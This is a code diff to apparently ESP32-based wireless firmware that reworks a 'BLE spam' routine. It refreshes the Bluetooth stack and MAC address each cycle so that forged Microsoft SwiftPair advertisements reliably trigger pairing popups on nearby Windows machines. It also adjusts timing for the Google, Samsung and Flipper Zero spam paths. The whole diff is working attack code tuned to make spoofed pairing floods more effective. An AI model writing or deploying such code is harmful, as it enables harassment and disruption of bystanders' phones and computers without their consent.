@@ -6180,18 +6180,46 @@ void WiFiScan::executeBLESpam(EBLEPayloadType type) {
         }
       }
     }
-    else if ((type == Microsoft) ||
-             (type == Google) ||
+    else if (type == Microsoft) {
+      // Reliability-first SwiftPair path: create a fresh advertiser every cycle.
+      // This matches the original behavior that Windows detects more consistently,
+      // while still using the logical rotating name pool in the Microsoft payload.
+      if (this->ble_initialized) {
+        NimBLEDevice::deinit();
+        this->ble_initialized = false;
+      }
+
+      this->setBaseMacAddress(macAddr);
+
+      NimBLEDevice::init("");
+
+      #ifdef HAS_NIMBLE_2
+        if (!NimBLEDevice::setPower(20))
+          Serial.println("Failed to set NimBLE output power");
+      #endif
+
+      NimBLEServer *pServer = NimBLEDevice::createServer();
+
+      pAdvertising = pServer->getAdvertising();
+
+      NimBLEAdvertisementData advertisementData = this->GetUniversalAdvertisementData(Microsoft);
+      pAdvertising->setAdvertisementData(advertisementData);
+
+      pAdvertising->start();
+      delay(30);
+      pAdvertising->stop();
+
+      NimBLEDevice::deinit();
+      this->last_bt_spam_update = now_time;
+      this->last_bt_spam_type = Microsoft;
+    }
+    else if ((type == Google) ||
              (type == Samsung) ||
              (type == FlipperZero)) {
       // Keep the BLE stack alive across consecutive calls for the same spam type so
       // packets go out back-to-back instead of paying a full NimBLE init/deinit cost
       // every call.
-      //
-      // Windows SwiftPair popups are more aggressively deduplicated than iOS popups,
-      // so refresh the Microsoft session more frequently (new MAC + new payload) while
-      // still keeping brief back-to-back bursts between full stack resets.
-      uint32_t session_window_ms = (type == Microsoft) ? 120 : 1000;
+      uint32_t session_window_ms = 1000;
       bool need_new_session = (!this->ble_initialized) ||
                               (this->last_bt_spam_type != type) ||
                               (now_time - this->last_bt_spam_update > session_window_ms);
@@ -6222,7 +6250,7 @@ void WiFiScan::executeBLESpam(EBLEPayloadType type) {
       }
 
       pAdvertising->start();
-      delay((type == Microsoft) ? 35 : 10);
+      delay(10);
       pAdvertising->stop();
     }
   #endif
